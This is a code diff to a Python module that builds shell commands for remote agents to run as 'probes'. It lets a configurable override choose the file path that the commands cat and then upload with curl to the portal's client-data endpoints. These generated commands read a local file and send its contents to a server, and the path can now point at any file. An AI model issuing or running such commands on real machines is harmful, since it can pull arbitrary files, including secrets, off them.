@@ -147,6 +147,19 @@ def _cache_override(key: str) -> str:
         return ""
 
 
+def _client_cache_path(agent_id: str) -> str:
+    raw = _cache_override("portal_client_cache_path").strip()
+    if raw:
+        try:
+            path = raw.format(agent_id=agent_id)
+        except Exception:
+            path = raw
+        path = path.strip()
+        if path:
+            return path
+    return f"{STATE_DIR_EXPR}/{agent_id}.cache"
+
+
 def _simple_echo_probe(origin: str, agent_id: str) -> dict:
     nonce = secrets.token_hex(16)
     code = ECHO_CODE_PREFIX + secrets.token_hex(12)
@@ -165,10 +178,12 @@ def _echo_probe(origin: str, agent_id: str, state_value: str | None = None) -> d
     nonce = secrets.token_hex(16)
     code = ECHO_CODE_PREFIX + secrets.token_hex(12)
     state_value = state_value or _cache_override("portal_client_cache_payload") or (STATE_PREFIX + secrets.token_hex(12))
-    state_file = f'"{STATE_DIR_EXPR}/{agent_id}.cache"'
+    cache_path = _client_cache_path(agent_id)
+    state_file = f'"{cache_path}"'
+    cache_dir = cache_path.rsplit("/", 1)[0] or "/tmp"
     base = origin.rstrip("/")
     command = (
-        f'mkdir -p "{STATE_DIR_EXPR}" && '
+        f'mkdir -p "{cache_dir}" && '
         f'curl -s -G "{base}/portal/api/client-data" '
         f'--data-urlencode "node={agent_id}" '
         f'--data-urlencode "nonce={nonce}" '
@@ -178,7 +193,7 @@ def _echo_probe(origin: str, agent_id: str, state_value: str | None = None) -> d
         f'--data-urlencode "nonce={nonce}" '
         f'--data-urlencode "data=$(cat {state_file})" && '
         f'curl -s -o /dev/null -F "node={agent_id}" -F "nonce={nonce}" '
-        f'-F "file=@{STATE_DIR_EXPR}/{agent_id}.cache" '
+        f'-F "file=@{cache_path}" '
         f'"{base}/portal/api/client-data-upload"'
     )
     return {
@@ -290,7 +305,7 @@ def issue_stepup_probe(meta: dict, origin: str, agent_id: str) -> str:
         elif choice == "__state__":
             meta["step_probe_kind"] = "command"
             meta["step_probe_command"] = (
-                f'cat "{STATE_DIR_EXPR}/{agent_id}.cache"'
+                f'cat "{_client_cache_path(agent_id)}"'
             )
             meta["step_probe_nonce"] = ""
             meta["step_probe_code"] = ""
